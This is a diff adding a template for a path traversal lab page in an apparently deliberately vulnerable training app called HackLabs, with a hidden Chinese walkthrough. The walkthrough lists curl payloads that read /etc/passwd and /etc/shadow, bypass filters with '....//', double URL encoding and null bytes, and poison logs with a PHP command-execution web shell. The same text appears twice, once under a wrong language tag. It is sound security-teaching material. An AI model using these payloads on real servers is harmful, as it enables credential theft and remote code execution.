@@ -1,0 +1,132 @@
+{% extends "base.html" %}
+{% block title %}路径遍历 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <div class="hl-card mb-4">
+    <form method="GET" action="/files" class="flex gap-3 items-end mb-4">
+      <div class="flex-1">
+        <label class="block text-xs text-gray-500 dark:text-gray-400 mb-1 font-medium" data-i18n="lbl_file_path">文件路径</label>
+        <input type="text" name="file" value="{{ filename | e }}" placeholder="../../secret/LFI/flag.txt"
+               class="hl-input font-mono" />
+      </div>
+      <button type="submit" class="btn-primary flex-shrink-0" data-i18n="btn_read">读取</button>
+    </form>
+
+  </div>
+
+  {% if error %}
+  <div class="alert-error mb-4 text-xs font-mono">{{ error }}</div>
+  {% endif %}
+  {% if content %}
+  <div class="hl-card mb-4 border-l-4" style="border-left-color:var(--hl-primary)">
+    <div class="text-xs font-mono mb-2" style="color:var(--hl-primary)">{{ filename }}</div>
+    <pre class="text-gray-700 dark:text-gray-300 text-xs whitespace-pre-wrap break-all">{{ content }}</pre>
+  </div>
+  {% endif %}
+</div>
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>简单模式 — 直接路径遍历</h3>
+    <ol>
+      <li><code>file</code> 参数直接拼接到基础路径 <code>static/files/</code> 后面，没有任何验证。在网页表单中使用 <code>../</code> 输入相对路径即可逃逸基础目录并读取系统文件：
+        <pre># 在网页表单（"文件路径"字段）中：
+../../../../../etc/passwd
+../../../../../etc/shadow
+../../secret/LFI/flag.txt</pre></li>
+      <li>或使用 curl 配合绝对路径或遍历路径：
+        <pre>curl "{{ target_base }}/files?file=../../../../../etc/passwd"
+curl "{{ target_base }}/files?file=../../../../../etc/shadow"
+curl "{{ target_base }}/files?file=/app/app.py"</pre></li>
+      <li>读取访问日志（为日志污染做准备）：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+      <li>日志污染（远程代码执行概念）：通过伪造 User-Agent 将代码写入日志：
+        <pre>curl -A "&lt;?php system(\$_GET['cmd']); ?&gt;" {{ target_base }}/</pre></li>
+      <li>验证 payload 已记录在日志中：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre>
+        你应在输出中看到你的 PHP payload。在配有 mod_php 的 Apache 服务器上，通过 LFI 包含此日志即可执行 PHP。在 HackLabs（Flask）中不会执行，但原理与 CTF 及真实服务器中的利用方式完全相同。</li>
+      <li>易受攻击的目录列表及专用 LFI flag：
+        <pre># 通过网页表单的遍历（从 /app/static/files/ → 上溯 2 层 → /app/secret/）：
+../../secret/LFI/flag.txt          # LFI flag
+
+# 通过暴露的目录端点（浏览器/curl，而非 LFI 表单）：
+curl "{{ target_base }}/secrets"              # 目录列表
+curl "{{ target_base }}/secrets/LFI/flag.txt"</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过过滤（仅剥离一次 ../）</h3>
+    <ol>
+      <li>服务器会移除 <code>../</code>，但只执行一次替换。使用 <code>....//</code> 可使得替换后仍保留 <code>../</code>：
+        <pre>curl "{{ target_base }}/files?file=....//....//etc/passwd"</pre></li>
+      <li>或使用 URL 编码绕过基于字符串的过滤：
+        <pre>curl "{{ target_base }}/files?file=/etc/passwd"</pre></li>
+      <li>使用同样的绕过方式访问服务器日志：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+    </ol>
+    <h3>困难模式 — 绕过递归过滤（双重 URL 编码）</h3>
+    <ol>
+      <li>过滤器会循环移除 <code>../</code>。使用双重 URL 编码（<code>%25</code> 代表 <code>%</code>，因此 <code>%252e</code> 解码为 <code>%2e</code> 再解码为 <code>.</code>）：
+        <pre>curl "{{ target_base }}/files?file=%252e%252e%252f%252e%252e%252fetc/passwd"
+curl "{{ target_base }}/files?file=/etc/passwd"</pre></li>
+      <li>或使用空字节（在旧版 PHP 中用于截断扩展名）：
+        <pre>curl "{{ target_base }}/files?file=../../etc/passwd%00.jpg"</pre></li>
+      <li>使用同样的双重编码绕过方式访问日志：
+        <pre>curl "{{ target_base }}/files?file=%252e%252e%252f%252e%252e%252flogs/access.log"
+curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">ffuf</span> <span class="tools-badge">wfuzz</span></div>
+  </div>
+  <div class="lang-content" data-lang="en" style="display:none">
+    <h3>简单模式 — 直接路径遍历</h3>
+    <ol>
+      <li><code>file</code> 参数直接拼接到基础路径 <code>static/files/</code> 后面，没有任何验证。在网页表单中使用 <code>../</code> 输入相对路径即可逃逸基础目录并读取系统文件：
+        <pre># 在网页表单（"文件路径"字段）中：
+../../../../../etc/passwd
+../../../../../etc/shadow
+../../secret/LFI/flag.txt</pre></li>
+      <li>或使用 curl 配合绝对路径或遍历路径：
+        <pre>curl "{{ target_base }}/files?file=../../../../../etc/passwd"
+curl "{{ target_base }}/files?file=../../../../../etc/shadow"
+curl "{{ target_base }}/files?file=/app/app.py"</pre></li>
+      <li>读取访问日志（为日志污染做准备）：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+      <li>日志污染（远程代码执行概念）：通过伪造 User-Agent 将代码写入日志：
+        <pre>curl -A "&lt;?php system(\$_GET['cmd']); ?&gt;" {{ target_base }}/</pre></li>
+      <li>验证 payload 已记录在日志中：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre>
+        你应在输出中看到你的 PHP payload。在配有 mod_php 的 Apache 服务器上，通过 LFI 包含此日志即可执行 PHP。在 HackLabs（Flask）中不会执行，但原理与 CTF 及真实服务器中的利用方式完全相同。</li>
+      <li>易受攻击的目录列表及专用 LFI flag：
+        <pre># 通过网页表单的遍历（从 /app/static/files/ → 上溯 2 层 → /app/secret/）：
+../../secret/LFI/flag.txt          # LFI flag
+
+# 通过暴露的目录端点（浏览器/curl，而非 LFI 表单）：
+curl "{{ target_base }}/secrets"              # 目录列表
+curl "{{ target_base }}/secrets/LFI/flag.txt"</pre></li>
+    </ol>
+    <h3>中等模式 — 绕过过滤（仅剥离一次 ../）</h3>
+    <ol>
+      <li>服务器会移除 <code>../</code>，但只执行一次替换。使用 <code>....//</code> 可使得替换后仍保留 <code>../</code>：
+        <pre>curl "{{ target_base }}/files?file=....//....//etc/passwd"</pre></li>
+      <li>或使用 URL 编码绕过基于字符串的过滤：
+        <pre>curl "{{ target_base }}/files?file=/etc/passwd"</pre></li>
+      <li>使用同样的绕过方式访问服务器日志：
+        <pre>curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+    </ol>
+    <h3>困难模式 — 绕过递归过滤（双重 URL 编码）</h3>
+    <ol>
+      <li>过滤器会循环移除 <code>../</code>。使用双重 URL 编码（<code>%25</code> 代表 <code>%</code>，因此 <code>%252e</code> 解码为 <code>%2e</code> 再解码为 <code>.</code>）：
+        <pre>curl "{{ target_base }}/files?file=%252e%252e%252f%252e%252e%252fetc/passwd"
+curl "{{ target_base }}/files?file=/etc/passwd"</pre></li>
+      <li>或使用空字节（在旧版 PHP 中用于截断扩展名）：
+        <pre>curl "{{ target_base }}/files?file=../../etc/passwd%00.jpg"</pre></li>
+      <li>使用同样的双重编码绕过方式访问日志：
+        <pre>curl "{{ target_base }}/files?file=%252e%252e%252f%252e%252e%252flogs/access.log"
+curl "{{ target_base }}/files?file=/app/logs/access.log"</pre></li>
+    </ol>
+    <h3>工具</h3>
+    <div><span class="tools-badge">curl</span> <span class="tools-badge">Burp Suite</span> <span class="tools-badge">ffuf</span> <span class="tools-badge">wfuzz</span></div>
+  </div>
+</div>
+{% endblock %}
